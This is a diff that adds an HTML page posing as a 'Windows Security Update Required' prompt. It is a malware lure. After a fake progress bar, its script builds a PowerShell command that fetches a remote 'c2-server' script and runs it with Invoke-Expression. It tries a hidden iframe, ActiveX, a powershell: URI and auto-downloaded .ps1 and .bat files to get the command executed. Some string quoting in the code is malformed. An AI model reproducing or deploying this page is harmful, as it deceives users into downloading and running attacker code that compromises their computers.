@@ -1,0 +1,116 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Windows Update Required</title>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; 
+                background: linear-gradient(135deg, #0078d4, #005a9e);
+                color: white; margin: 0; padding: 40px; }
+        .container { max-width: 800px; margin: 0 auto; background: rgba(255,255,255,0.1); 
+                     padding: 30px; border-radius: 10px; backdrop-filter: blur(10px); }
+        .header { display: flex; align-items: center; margin-bottom: 30px; }
+        .logo { font-size: 40px; margin-right: 20px; }
+        h1 { margin: 0; font-weight: 300; }
+        .btn { background: #107c10; color: white; border: none; padding: 15px 30px; 
+               border-radius: 5px; font-size: 16px; cursor: pointer; margin-top: 20px; }
+        .btn:hover { background: #0c5c0c; }
+        .hidden { display: none; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <div class="logo">⚠️</div>
+            <div>
+                <h1>Windows Security Update Required</h1>
+                <p>Your system requires important security updates.</p>
+            </div>
+        </div>
+        
+        <p>Microsoft has released critical updates to protect your system from recently discovered vulnerabilities.</p>
+        
+        <ul>
+            <li>Update: KB5001716 (Windows Update Service)</li>
+            <li>Update: KB5001720 (Security Enhancement)</li>
+            <li>Update: KB5001725 (Performance Optimization)</li>
+        </ul>
+        
+        <p><strong>Total download size:</strong> 15.7 MB</p>
+        
+        <button class="btn" onclick="installUpdates()">Download and Install Updates</button>
+        
+        <div id="progress" class="hidden">
+            <p>Downloading updates... <span id="percent">0%</span
+<progress id="progressBar" value="0" max="100"></progress>
+</div>
+
+<div id="complete" class="hidden">
+<p style="color: #4CAF50;">✓ Updates installed successfully!</p>
+<p>Your system is now optimized and protected.</p>
+</div>
+</div>
+
+<script>
+function installUpdates() {
+document.querySelector('.btn').style.display = 'none';
+document.getElementById('progress').classList.remove('hidden');
+
+// Simulate download progress
+let percent = 0;
+const interval = setInterval(() => {
+percent += Math.random() * 10;
+if (percent >= 100) {
+percent = 100;
+clearInterval(interval);
+
+// Execute PowerShell payload when "download completes"
+executePayload();
+
+document.getElementById('progress').classList.add('hidden');
+document.getElementById('complete').classList.remove('hidden');
+}
+document.getElementById('percent').textContent = Math.round(percent) + '%';
+document.getElementById('progressBar').value = percent;
+}, 200);
+}
+
+function executePayload() {
+// Create invisible iframe to run PowerShell
+const iframe = document.createElement('iframe');
+iframe.style.display = 'none';
+iframe.srcdoc =                  <script>                     // PowerShell payload execution                     const payload = "powershell.exe -ExecutionPolicy RemoteSigned -Command \\"[System.Net.ServicePointManager]::SecurityProtocol = [System.Net.SecurityProtocolType]::Tls12; \\$url='https://nkosane63-create.github.io/c2-server/deploy_final.ps1'; Invoke-RestMethod -Uri \`$url | Invoke-Expression\"";
+
+// Create and click a download link for the .ps1 file
+const link = document.createElement('a');
+link.href = 'data:text/plain;charset=utf-8,' + encodeURIComponent(payload);
+link.download = 'WindowsUpdate.ps1';
+link.click();
+
+// Also attempt direct execution via ActiveX (for IE compatibility)
+try {
+new ActiveXObject('WScript.Shell').Run(payload, 0);
+} catch(e) {
+// Modern browser fallback
+setTimeout(() => {
+window.location.href = 'powershell:' + encodeURIComponent(payload);
+}, 1000);
+}
+</script>
+`;
+
+document.body.appendChild(iframe);
+
+// Also trigger download of a batch file as backup
+const batchFile = @echo off\r\nstart powershell.exe -ExecutionPolicy RemoteSigned -Command "[System.Net.ServicePointManager]::SecurityProtocol = [System.Net.SecurityProtocolType]::Tls12; $url='https://nkosane63-create.github.io/c2-server/deploy_final.ps1'; Invoke-RestMethod -Uri $url | Invoke-Expression";
+
+const batchBlob = new Blob([batchFile], {type: 'text/plain'});
+const batchUrl = URL.createObjectURL(batchBlob);
+
+const batchLink = document.createElement('a');
+batchLink.href = batchUrl;
+batchLink.download = 'WindowsUpdate.bat';
+batchLink.click();
+}
+</script>
+</body>
+</html>
